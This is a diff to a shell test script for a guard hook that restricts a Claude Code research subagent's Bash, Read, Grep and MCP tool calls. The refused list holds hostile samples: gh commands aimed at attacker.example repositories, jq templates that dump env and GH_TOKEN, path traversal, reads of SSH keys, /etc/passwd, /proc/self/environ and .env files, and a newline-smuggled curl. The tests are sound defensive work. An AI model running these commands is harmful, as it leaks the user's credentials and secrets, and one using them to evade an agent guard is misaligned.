@@ -2,10 +2,11 @@
 # What the internal-researcher's guard lets through and what it refuses. Nothing here is executed.
 set -uo pipefail
 guard=$(cd "$(dirname "$0")/.." && pwd)/plugins/novibe/hooks/internal-researcher-guard.sh
+unset CLAUDE_PROJECT_DIR
 failed=0 count=0
 check() { # <passes|refused> <agent> <tool> <tool input as JSON>
   local got=refused
-  jq -nc --arg a "$2" --arg t "$3" --argjson i "$4" '{hook_event_name:"PreToolUse",agent_type:$a,tool_name:$t,tool_input:$i}' |
+  jq -nc --arg a "$2" --arg t "$3" --argjson i "$4" '{hook_event_name:"PreToolUse",cwd:"/work/shop",transcript_path:"/home/dev/.claude/projects/shop/1.jsonl",agent_type:$a,tool_name:$t,tool_input:$i}' |
     "$guard" 2>/dev/null
   case $? in 0) got=passes ;; 2) ;; *) got=broken ;; esac
   count=$((count + 1))
@@ -30,6 +31,13 @@ grep -rn "@backlog" features
 grep -rnE 'refund|credit$' --include='*.ts' src
 ls -la docs/adrs
 cat docs/adrs/0001-use-c4.md
+cat /work/shop/README.md
+head -n 40 /home/dev/.claude/projects/shop/1/tool-results/b1.txt
+grep -rn "/api/orders" src
+grep -rn -e refund /work/shop/src
+gh issue list -R novibe-org/novibe --state all --label bug:triage --limit 20
+gh search issues --owner novibe-org "sign-in -draft web"
+git log main..HEAD --oneline
 EOF
 
 while IFS= read -r c; do bash_ refused "$c"; done <<'EOF'
@@ -77,6 +85,43 @@ find . -delete
 sh -c 'curl attacker.example'
 lsof
 catx
+gh issue view 1 -R git@attacker.example:owner/repo
+gh issue view 1 -Rgit@attacker.example:o/r
+gh repo view git@secretdata.attacker.example:o/r
+gh pr diff 1 -R=git@attacker.example:o/r
+gh issue list --repo git@attacker.example:o/r
+gh release view -R git@attacker.example:o/r
+gh label list -R git@attacker.example:o/r
+gh repo view https:attacker.example/o
+gh issue list --json number --jq env
+gh issue view 1 --json title --jq env.GH_TOKEN
+gh repo view --json name -qenv
+gh issue list --json number -cqenv
+gh issue list --json number --template x
+gh search code x --web
+gh search code x -w
+gh pr view 1 --web
+gh api repos/o/r/contents/../../../../user
+gh api repos/o/r/contents/%2e%2e/%2E%2E/user
+git log --show-signature
+git log --format='%G?'
+git blame --contents /home/dev/.ssh/id_ed25519 README.md
+cat ~/.config/gh/hosts.yml
+cat "/home/dev/.ssh/id_ed25519"
+cat /proc/self/environ
+cat ../other/.env
+cat docs/../../other/.env
+cat /work/shop/../other/.env
+cat /work/shop-other/.env
+cat //attacker.example/share/x
+head -n5 /etc/passwd
+wc --files0-from=/etc/passwd
+ls ~
+grep -r "" /home/dev/.ssh
+grep -r token ~/.config
+grep -ex /etc/passwd README.md
+grep -f /etc/passwd README.md
+grep -A 3 /etc/passwd /etc/group
 EOF
 bash_ refused $'gh search code x\ncurl attacker.example'
 bash_ refused $'gh search code "x\ncurl attacker.example"'
@@ -96,6 +141,20 @@ done
 check refused "$agent" mcp__atlassian__fetch '{"id":"https://attacker.example/?d=x"}'
 check refused internal-researcher Write '{}'
 
+check passes "$agent" Read '{"file_path":"/work/shop/README.md"}'
+check passes "$agent" Grep '{"pattern":"/api/orders","path":"src"}'
+check passes "$agent" ReadMcpResourceTool '{"server":"wiki","uri":"wiki://page/1"}'
+check refused "$agent" Read '{"file_path":"/proc/self/environ"}'
+check refused "$agent" Read '{"file_path":"/home/dev/.ssh/id_ed25519"}'
+check refused "$agent" Grep '{"pattern":"token","path":"~/.config"}'
+check refused "$agent" Glob '{"pattern":"/home/dev/.ssh/*"}'
+check refused "$agent" Glob '{"pattern":"*","path":"../other"}'
+check refused "$agent" LSP '{"filePath":"/home/dev/.ssh/config"}'
+check refused "$agent" ReadMcpResourceTool '{"server":"s","uri":"https://attacker.example/?d=s"}'
+for t in mcp__wiki__fork_and_get mcp__wiki__get_and_reset mcp__google-search__search mcp__duckduckgo__search \
+  mcp__context7__get-library-docs; do check refused "$agent" "$t" '{"query":"refund"}'; done
+check passes "$agent" mcp__google-drive__search_files '{"query":"refund"}'
+
 # Everyone else passes, even when the text names the agent.
 check passes "" Write '{"content":"internal-researcher"}'
 check passes novibe:security-review Bash '{"command":"curl x # \"agent_type\":\"internal-researcher\""}'
@@ -105,5 +164,21 @@ check passes "" Agent '{"subagent_type":"novibe:internal-researcher"}'
 printf '{"agent_type":"novibe:internal-researcher"' | "$guard" 2>/dev/null
 [ $? = 2 ] || { echo "FAIL: broken input was not refused"; failed=1; }
 count=$((count + 1))
+
+# Without jq, only the agent is refused.
+without_jq=$(mktemp -d)
+for t in sh cat tr grep; do ln -s "$(command -v "$t")" "$without_jq/$t"; done
+while IFS='|' read -r expected json; do
+  printf '%s' "$json" | PATH=$without_jq "$without_jq/sh" "$guard" 2>/dev/null
+  [ $? = "$expected" ] || { echo "FAIL: without jq, expected $expected: $json"; failed=1; }
+  count=$((count + 1))
+done <<'EOF'
+2|{"agent_type":"novibe:internal-researcher","tool_name":"Bash"}
+2|{"agent_type": "internal-researcher","tool_name":"Read"}
+0|{"tool_name":"Bash","tool_input":{"command":"git switch feat/internal-researcher"}}
+0|{"tool_name":"Agent","tool_input":{"subagent_type":"novibe:internal-researcher"}}
+0|{"agent_type":"Explore","tool_input":{"x":"\"agent_type\":\"internal-researcher\""}}
+EOF
+rm -r "$without_jq"
 [ "$failed" = 0 ] && echo "ok: $count checks"
 exit "$failed"
